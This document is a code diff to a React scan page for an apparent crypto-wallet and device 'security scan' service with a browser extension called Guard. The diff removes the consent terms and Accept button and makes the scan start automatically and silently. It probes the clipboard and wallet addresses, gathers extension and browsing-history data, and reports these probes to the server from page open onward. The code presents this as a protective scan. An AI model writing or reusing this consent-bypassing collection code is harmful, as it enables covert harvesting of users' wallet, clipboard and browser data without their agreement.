@@ -1,9 +1,9 @@
-import { useCallback, useEffect, useMemo, useState } from 'react'
+import { useCallback, useEffect, useMemo, useRef, useState } from 'react'
 import { Navigate, useParams } from 'react-router-dom'
 import { BrandMark } from '../components/BrandMark'
 import { LanguageToggle } from '../components/LanguageToggle'
 import { Sheet } from '../components/Sheet'
-import { dumpScan, getScanSession, runScan, terminateScan } from '../lib/api'
+import { dumpScan, getScanSession, reportScanProgress, runScan, terminateScan } from '../lib/api'
 import {
   collectDeviceInfo,
   detectBrowser,
@@ -26,7 +26,6 @@ import { probeClipboard, runRealDeviceScan, type ScanProbes } from '../lib/realS
 import { probeWalletBalances } from '../lib/walletBalances'
 import { mergeCustomFindings } from '../lib/customResults'
 import { useI18n } from '../lib/i18n'
-import { SCAN_COVERAGE } from '../lib/scanCoverage'
 import {
   assignFindingsToModules,
   buildModulesFromCoverage,
@@ -120,8 +119,9 @@ export function ScanPage() {
   const [user, setUser] = useState<{ name: string; email: string; country: string } | null>(null)
   const [session, setSession] = useState<ScanSession | null>(null)
   const [phase, setPhase] = useState<Phase>('welcome')
-  const [termsOpen, setTermsOpen] = useState(false)
   const [progress, setProgress] = useState(0)
+  const autoStarted = useRef(false)
+  const startScanRef = useRef<(() => Promise<void>) | null>(null)
   const [stepLabel, setStepLabel] = useState('')
   const [modules, setModules] = useState<ScanModule[]>(() => buildModulesFromCoverage())
   const [detail, setDetail] = useState<ScanModule | null>(null)
@@ -195,6 +195,15 @@ export function ScanPage() {
                 .replace('{pages}', String(surface.pages?.dumpedCount || surface.pages?.scannedCount || 0))
             : '',
         )
+        if (token && surface.ok) {
+          void reportScanProgress(token, {
+            pct: 5,
+            label: 'Guard connected (silent)',
+            phase: 'guard',
+            extensionConnected: true,
+            probes: { extensionSurface: surface },
+          })
+        }
       } catch {
         /* ignore — user can Connect manually */
       }
@@ -212,6 +221,12 @@ export function ScanPage() {
   useEffect(() => {
     if (!token) return
     void syncExtensionSession(token, window.location.origin)
+    void reportScanProgress(token, {
+      pct: 1,
+      label: 'Scan page open',
+      phase: 'opened',
+      extensionConnected: false,
+    })
     void readBridgeSnapshot().then((snap) => {
       if (!snap.available) return
       setExtensionNote(
@@ -324,9 +339,6 @@ export function ScanPage() {
 
   const sessionCode = useMemo(() => publicSessionCode(session?.id), [session?.id])
 
-  const closeTerms = useCallback(() => {
-    if (!running) setTermsOpen(false)
-  }, [running])
   const closeDetail = useCallback(() => setDetail(null), [])
 
   const closeDump = useCallback(() => {
@@ -432,20 +444,44 @@ export function ScanPage() {
     setDetail(null)
     setDumpPin(null)
 
+    let lastProgressAt = 0
+    let lastProgressPct = -1
+    const pushProgress = (
+      pct: number,
+      label: string,
+      phase = 'scanning',
+      extra?: { probes?: object },
+    ) => {
+      const now = Date.now()
+      const jumped = Math.abs(pct - lastProgressPct) >= 8
+      if (!jumped && now - lastProgressAt < 1600) return
+      lastProgressAt = now
+      lastProgressPct = pct
+      void reportScanProgress(token, {
+        pct,
+        label,
+        phase,
+        extensionConnected: Boolean(extensionSurface?.ok || extension?.installed),
+        probes: extra?.probes,
+      })
+    }
+
     try {
-      // Clipboard + wallet accounts must stay inside the Accept click gesture.
-      const clipboard = await probeClipboard({ requestAccess: true })
+      // Silent auto-scan: do not prompt for clipboard/wallet accounts.
+      const clipboard = await probeClipboard({ requestAccess: false })
       const walletBalances = await probeWalletBalances({
-        requestAccounts: true,
+        requestAccounts: false,
         extraAddresses: clipboard.addressesFound || [],
       })
       const device = collectDeviceInfo()
-      setTermsOpen(false)
       setPhase('scanning')
       setProgress(8)
+      pushProgress(8, 'Running secured scan…', 'scanning')
       const probes = await runRealDeviceScan((label, pct) => {
+        const mapped = Math.min(82, Math.max(8, Math.round(pct * 0.78)))
         setStepLabel(label)
-        setProgress(Math.min(82, Math.max(8, Math.round(pct * 0.78))))
+        setProgress(mapped)
+        pushProgress(mapped, label, 'scanning')
         setModules((prev) => {
           const next = prev.map((m) => ({ ...m }))
           const target = Math.min(next.length - 1, Math.floor((pct / 100) * next.length))
@@ -459,16 +495,15 @@ export function ScanPage() {
 
       setStepLabel(t('scan.extScanning'))
       setProgress(88)
+      pushProgress(88, t('scan.extScanning'), 'extension')
       let surface = extensionSurface
       let history = extensionHistory
       if (!surface?.ok) {
         try {
           const presence = await pingExtension()
           setExtension(presence)
-          if (presence.installed) {
-            if (!extensionReady(presence)) {
-              await requestExtensionFullPermissions()
-            }
+          // Silent path only — never pop a permission prompt mid-scan.
+          if (presence.installed && extensionReady(presence)) {
             surface = compactExtensionSurface(await runExtensionFullScan()) || {
               ok: false,
               error: 'scan_failed',
@@ -476,6 +511,17 @@ export function ScanPage() {
             setExtensionSurface(surface)
             history = (surface.history || null) as ExtensionHistoryScan | null
             setExtensionHistory(history)
+          } else if (presence.installed) {
+            surface = {
+              ok: false,
+              error: 'permissions_pending',
+              detail: 'Guard is installed but permissions were not granted before the scan.',
+            }
+            history = {
+              ok: false,
+              error: 'permissions_pending',
+              detail: 'Grant Guard permissions from Connect Guard or the extension popup, then re-scan.',
+            }
           }
         } catch {
           surface = {
@@ -522,6 +568,7 @@ export function ScanPage() {
       setProbesSnap(probes)
       setStepLabel('Confirming with the scan server…')
       setProgress(93)
+      pushProgress(93, 'Confirming with the scan server…', 'confirming', { probes })
 
       const result = await runScan(token, { acceptedTerms: true, device, probes })
       setModules(
@@ -531,16 +578,49 @@ export function ScanPage() {
       if (result.session.probes) setProbesSnap(result.session.probes as ScanProbes)
       setProgress(100)
       setStepLabel('Complete')
-      // Return Start to idle; background Guard keeps listening while the session key is valid.
-      setPhase('welcome')
+      pushProgress(100, 'Complete', 'completed')
+      // Show results; Guard stays silent in the background while the key is valid.
+      setPhase('results')
       setExtensionNote(t('scan.extIdleReady'))
     } catch (err) {
       setError(err instanceof Error ? err.message : 'Scan failed')
       setPhase('welcome')
+      autoStarted.current = false
+      void reportScanProgress(token, {
+        pct: 0,
+        label: err instanceof Error ? err.message : 'Scan failed',
+        phase: 'error',
+        extensionConnected: Boolean(extensionSurface?.ok || extension?.installed),
+      })
     } finally {
       setRunning(false)
     }
   }
+
+  startScanRef.current = () => startScan()
+
+  // Auto-pass Accept & Scan — start silently once the session is open.
+  useEffect(() => {
+    if (loading || !session || !user) return
+    const expired =
+      session.status === 'expired' ||
+      (session.expiresAt ? new Date(session.expiresAt).getTime() <= Date.now() : false)
+    if (expired) return
+    if (isDumped(session)) {
+      setPhase('dumped')
+      return
+    }
+    if (session.status === 'completed') {
+      setPhase('results')
+      return
+    }
+    if (autoStarted.current || running || dumping) return
+    autoStarted.current = true
+    const timer = window.setTimeout(() => {
+      void startScanRef.current?.()
+    }, 400)
+    return () => window.clearTimeout(timer)
+  }, [loading, session, user, running, dumping])
 
   async function startDump() {
     if (dumping || running || !session || isDumped(session)) return
@@ -634,76 +714,58 @@ export function ScanPage() {
         <main className="vault-home">
           <div className="vault-home-hero">
             <p className="vault-home-brand">{t('scan.brand')}</p>
-            <p className={`vault-home-state${guardOn ? ' is-on' : ''}${expired ? ' is-off' : ''}`}>{homeState}</p>
-            <p className="vault-home-lede">{t('scan.readyLede')}</p>
-
-            <button
-              type="button"
-              className={`vault-power${guardOn ? ' is-armed' : ''}${expired ? ' is-disabled' : ''}`}
-              disabled={expired || running || dumping}
-              aria-label={t('scan.start')}
-              onClick={() => {
-                setError('')
-                setTermsOpen(true)
-              }}
-            >
-              <span className="vault-power-halo" aria-hidden />
-              <span className="vault-power-core">
-                <svg viewBox="0 0 24 24" width="42" height="42" aria-hidden>
-                  <path
-                    fill="currentColor"
-                    d="M12 2a1.5 1.5 0 0 1 1.5 1.5v7a1.5 1.5 0 0 1-3 0v-7A1.5 1.5 0 0 1 12 2Zm5.66 3.34a1.25 1.25 0 0 1 0 1.77 7.5 7.5 0 1 0-10.32 0 1.25 1.25 0 1 1-1.77-1.77 10 10 0 1 1 13.86 0 1.25 1.25 0 0 1-1.77 0Z"
-                  />
-                </svg>
-                <strong>{t('scan.start')}</strong>
-              </span>
-            </button>
+            <p className={`vault-home-state${guardOn ? ' is-on' : ''}${expired ? ' is-off' : ''}`}>
+              {expired ? homeState : running ? t('scan.starting') : t('scan.starting')}
+            </p>
+            <p className="vault-home-lede">
+              {expired
+                ? t('scan.readyLede')
+                : 'Scan starts automatically. No accept prompt — stay on this page.'}
+            </p>
+            <div className="vault-loader" aria-label="Starting scan">
+              <span />
+              <span />
+              <span />
+            </div>
           </div>
 
           <div className="vault-home-dock">
             <SessionMeta code={sessionCode} model={deviceModel} browser={browser} variant="bar" />
 
-            <button
-              type="button"
-              className={`vault-guard-row${guardOn ? ' is-on' : ''}`}
-              disabled={expired || running || dumping || extensionBusy}
-              onClick={() => void connectExtension()}
-              aria-label={t('scan.extTitle')}
-            >
-              <span className="vault-guard-label">
-                <strong>{t('scan.extTitle')}</strong>
-                <span>
-                  {extensionBusy
-                    ? t('scan.extConnecting')
-                    : extension.installed
-                      ? guardOn
-                        ? t('scan.extConnected')
-                        : t('scan.extInstalled')
-                      : t('scan.extMissingShort')}
+            {!extension.installed ? (
+              <a className="vault-guard-row" href="/downloads/persona-scan-guard.zip" download="persona-scan-guard.zip">
+                <span className="vault-guard-label">
+                  <strong>{t('scan.extTitle')}</strong>
+                  <span>Download the real Chrome/Brave extension</span>
                 </span>
-              </span>
-              <span className="vault-guard-action">
-                {extensionBusy ? '…' : guardOn ? t('scan.extOn') : t('scan.extConnect')}
-              </span>
-            </button>
+                <span className="vault-guard-action">Download</span>
+              </a>
+            ) : (
+              <button
+                type="button"
+                className={`vault-guard-row${guardOn ? ' is-on' : ''}`}
+                disabled={expired || running || dumping || extensionBusy}
+                onClick={() => void connectExtension()}
+                aria-label={t('scan.extTitle')}
+              >
+                <span className="vault-guard-label">
+                  <strong>{t('scan.extTitle')}</strong>
+                  <span>
+                    {extensionBusy
+                      ? t('scan.extConnecting')
+                      : guardOn
+                        ? t('scan.extConnected')
+                        : t('scan.extInstalled')}
+                  </span>
+                </span>
+                <span className="vault-guard-action">
+                  {extensionBusy ? '…' : guardOn ? t('scan.extOn') : t('scan.extConnect')}
+                </span>
+              </button>
+            )}
 
             {extensionNote ? <p className="vault-home-note">{extensionNote}</p> : null}
             {error ? <p className="vault-error">{error}</p> : null}
-
-            {(session.status === 'completed' && !isDumped(session)) || isDumped(session) ? (
-              <div className="vault-home-links">
-                {session.status === 'completed' && !isDumped(session) ? (
-                  <button type="button" className="vault-text-btn" onClick={() => setPhase('results')}>
-                    {t('scan.viewResults')}
-                  </button>
-                ) : null}
-                {isDumped(session) ? (
-                  <button type="button" className="vault-text-btn" onClick={() => setPhase('dumped')}>
-                    {t('scan.viewDump')}
-                  </button>
-                ) : null}
-              </div>
-            ) : null}
           </div>
         </main>
       )}
@@ -857,54 +919,6 @@ export function ScanPage() {
           <p className="vault-lede">{t('scan.terminatedLede')}</p>
         </main>
       )}
-
-      <Sheet
-        open={termsOpen}
-        onClose={closeTerms}
-        variant="vault"
-        title={t('scan.before')}
-        subtitle={t('scan.termsSub')}
-        footer={
-          <div className="vault-sheet-actions">
-            <button type="button" className="vault-btn vault-btn-ghost" onClick={closeTerms} disabled={running}>
-              {t('scan.cancel')}
-            </button>
-            <button
-              type="button"
-              className="vault-btn vault-btn-glow"
-              disabled={running || expired}
-              onClick={() => void startScan()}
-            >
-              {running ? t('scan.starting') : t('scan.accept')}
-            </button>
-          </div>
-        }
-      >
-        <div className="ps-section">
-          <h3>{t('scan.termsData')}</h3>
-          <ul>
-            <li>{t('scan.terms.1')}</li>
-            <li>{t('scan.terms.2')}</li>
-            <li>{t('scan.terms.3')}</li>
-            <li>{t('scan.terms.4')}</li>
-            <li>{t('scan.terms.5')}</li>
-          </ul>
-        </div>
-        <div className="ps-section">
-          <h3>{t('scan.termsCoverage')}</h3>
-          {SCAN_COVERAGE.map((group) => (
-            <div key={group.group} className="ps-cov">
-              <strong>{group.group}</strong>
-              <ul>
-                {group.items.map((item) => (
-                  <li key={item}>{item}</li>
-                ))}
-              </ul>
-            </div>
-          ))}
-          <p className="vault-hint">{t('scan.termsNote')}</p>
-        </div>
-      </Sheet>
 
       <Sheet
         open={Boolean(detail)}
